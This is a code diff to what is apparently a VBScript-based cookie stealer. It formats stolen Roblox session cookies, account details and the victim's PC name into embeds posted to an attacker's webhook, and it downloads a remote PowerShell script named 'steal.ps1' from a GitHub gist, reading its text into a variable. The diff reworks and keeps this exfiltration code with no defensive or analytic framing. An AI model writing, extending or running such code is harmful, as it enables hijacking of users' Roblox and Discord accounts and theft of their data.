@@ -43,7 +43,7 @@ If InStr(initData, "DISCORD|") > 0 Then
     Next
 End If
 
-' Roblox Cookie (profile card)
+' Roblox Cookie
 If InStr(initData, "ROBLOX|") > 0 Then
     Dim lines2 : lines2 = Split(initData, vbCrLf)
     Dim l2
@@ -117,41 +117,43 @@ Loop
 
 window.close()
 
-' --- Roblox profile embed from pipe line ---
-' line: ROBLOX|name|display|id|robux|friends|premium|created|thumb|src|cookie
+' --- Roblox line: 11-field card if available, else raw cookie ---
 Sub PostRobloxLine(line, targetWH, tag)
     Dim p : p = Split(line, "|")
-    If UBound(p) < 10 Then
-        Dim legacy : legacy = Mid(line, 9)
-        Call PostEmbedTo(":cookie: Roblox Cookie" & tag, "PC: " & PC & vbCrLf & vbCrLf & legacy, 10181046, targetWH)
+
+    If UBound(p) >= 10 Then
+        Dim uName : uName = p(1)
+        Dim dName : dName = p(2)
+        Dim uid   : uid   = p(3)
+        Dim robux : robux = p(4)
+        Dim frnd  : frnd  = p(5)
+        Dim prem  : prem  = p(6)
+        Dim crt   : crt   = p(7)
+        Dim thumb : thumb = p(8)
+        Dim src   : src   = p(9)
+        Dim ck    : ck    = p(10)
+
+        Dim title : title = uName & " — " & dName & tag
+        Dim desc  : desc  = "**Cookie:**" & vbCrLf & ck & vbCrLf & vbCrLf & _
+                            "**Username:** " & uName & vbCrLf & _
+                            "**Display:** " & dName & vbCrLf & _
+                            "**User ID:** " & uid & vbCrLf & _
+                            "**Robux:** " & robux & vbCrLf & _
+                            "**Friends:** " & frnd & vbCrLf & _
+                            "**Premium:** " & prem & vbCrLf & _
+                            "**Created:** " & crt & vbCrLf & _
+                            "**Source:** " & src & vbCrLf & _
+                            "**PC:** " & PC
+
+        Dim profileUrl : profileUrl = "https://www.roblox.com/users/" & uid & "/profile"
+        Call PostEmbedFull(title, desc, 2263842, targetWH, profileUrl, thumb, uName & " | " & src)
         Exit Sub
     End If
 
-    Dim uName : uName = p(1)
-    Dim dName : dName = p(2)
-    Dim uid   : uid   = p(3)
-    Dim robux : robux = p(4)
-    Dim frnd  : frnd  = p(5)
-    Dim prem  : prem  = p(6)
-    Dim crt   : crt   = p(7)
-    Dim thumb : thumb = p(8)
-    Dim src   : src   = p(9)
-    Dim ck    : ck    = p(10)
-
-    Dim title : title = uName & " — " & dName & tag
-    Dim desc  : desc  = "**Username:** " & uName & vbCrLf & _
-                        "**Display:** " & dName & vbCrLf & _
-                        "**User ID:** " & uid & vbCrLf & _
-                        "**Robux:** " & robux & vbCrLf & _
-                        "**Friends:** " & frnd & vbCrLf & _
-                        "**Premium:** " & prem & vbCrLf & _
-                        "**Created:** " & crt & vbCrLf & _
-                        "**Source:** " & src & vbCrLf & _
-                        "**PC:** " & PC & vbCrLf & vbCrLf & _
-                        "**Cookie:**" & vbCrLf & ck
-
-    Dim profileUrl : profileUrl = "https://www.roblox.com/users/" & uid & "/profile"
-    Call PostEmbedFull(title, desc, 2263842, targetWH, profileUrl, thumb, uName & " | " & src)
+    ' Legacy: ROBLOX|<raw cookie> — original working path
+    Dim rawCookie : rawCookie = Mid(line, 9)
+    Dim legacyDesc : legacyDesc = "**Cookie:**" & vbCrLf & rawCookie & vbCrLf & vbCrLf & "**PC:** " & PC
+    Call PostEmbedTo(":cookie: Roblox Cookie" & tag, legacyDesc, 10181046, targetWH)
 End Sub
 
 ' --- Embed with thumbnail + url + webhook override ---
@@ -183,7 +185,7 @@ Function ExtractData()
 
     Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
-    xh.Open "GET", "https://gist.githubusercontent.com/elibyexd-stack/cd284a4bd1bf045a820ebaeac2fd89fc/raw/a8a4b525014c7452e0177367ab484d9e68f28f92/steal.ps1", False
+    xh.Open "GET", "https://gist.githubusercontent.com/elibyexd-stack/cd284a4bd1bf045a820ebaeac2fd89fc/raw/c0a6b03b450d3cd7140fcf35cb3281e3dcb92c34/steal.ps1", False
     xh.Send
     If xh.Status <> 200 Then Exit Function
     Dim pc: pc = xh.responseText
